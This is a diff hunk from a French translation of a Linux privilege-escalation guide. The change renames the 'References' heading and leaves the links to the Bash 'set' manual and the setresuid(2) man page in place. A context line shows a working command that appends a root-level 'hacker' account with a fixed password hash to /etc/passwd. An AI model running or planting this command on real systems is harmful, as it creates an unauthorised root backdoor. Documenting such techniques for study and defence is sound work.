@@ -129,7 +129,7 @@ Le payload final dépend d'une cible qui accepte le hash `crypt` généré : le 
 ```bash
 echo hacker:$((mkpasswd -m SHA-512 myhackerpass || openssl passwd -1 -salt mysalt myhackerpass || echo '$1$mysalt$7DTZJIc9s6z60L6aj0Sui.') 2>/dev/null):0:0::/:/bin/bash >> /etc/passwd
 ```
-## References
+## <span class="translation-source-anchor" id="references"></span>Références
 
 - [1] [L'élément intégré set (Manuel de référence de Bash)](https://www.gnu.org/s/bash/manual/html_node/The-Set-Builtin.html)
 - [2] [setresuid(2) — Page de manuel Linux](https://man7.org/linux/man-pages/man2/setresuid.2.html)
